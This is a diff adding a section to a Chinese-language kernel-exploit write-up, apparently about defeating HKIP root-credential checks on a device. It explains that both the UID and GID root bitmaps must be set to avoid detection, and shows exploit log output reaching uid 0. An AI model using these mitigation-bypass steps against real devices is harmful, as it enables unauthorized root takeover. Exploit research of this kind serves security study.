@@ -704,6 +704,24 @@ static inline bool hkip_get_bit(const u8 *bits, size_t pos, size_t max)
 NULL，不会把假锁的 `rb_root` 弄脏，因此链上随后的 `rt_mutex_enqueue()` 正常。
 
 
+---
+
+## 九·十三补、HKIP 有 UID 与 GID 两道检查，两道都要置位（`gl-cred-r33`）
+
+```
+[gl] hkip bit: bits=0xffffff9c8de0c000 pid=207 write@0xffffff9c8de0c014 rc=0
+[gl] write2/3 rc=0/0
+MARK_UID0 uid=0 euid=0 pid=207
+[pid:207]GID root escalation!          <- 第二道检查
+```
+
+`hkip_check_xid_root()` = `hkip_check_uid_root() ?: hkip_check_gid_root()`
+（`critdata.c:120-123`），而 `init_cred` 的 gid 也是 0。所以必须在
+`hkip_gid_root_bits` 里同样置位。两个数组都是页对齐的 `.bss` 对象
+（本机 `System.map`：`hkip_gid_root_bits` 0x…0c000、`hkip_uid_root_bits` 0x…0d000），
+kallsyms 都按名字能取到。
+
+
 ## 十、内核确实解引用了我们填的指针（三次对照）
 
 同一程序、同一偏移、同一时序，**只改 `waiter->lock` 的 8 个字节**：
